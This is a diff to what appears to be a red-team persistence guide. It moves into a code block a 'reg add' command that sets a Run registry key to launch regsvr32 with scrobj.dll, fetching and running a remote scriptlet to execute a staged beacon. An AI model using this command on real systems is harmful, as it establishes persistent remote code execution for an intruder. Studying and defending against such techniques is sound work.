@@ -13,7 +13,9 @@ Use the `reg add` to add a key to run a one-liner command to any of the followin
 * `HKCU:\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce`
 
 **Example: Adding a regsvr32 one-liner to execute a staged beacon as the SYSTEM user**
-`reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /V Callback /t REG_SZ /F /D "regsvr32 /s /n /u /i:http://172.16.179.136:80/a scrobj.dll"`
+```
+reg add "HKLM\Software\Microsoft\Windows\CurrentVersion\Run" /V Callback /t REG_SZ /F /D "regsvr32 /s /n /u /i:http://172.16.179.136:80/a scrobj.dll"
+```
 
 
 
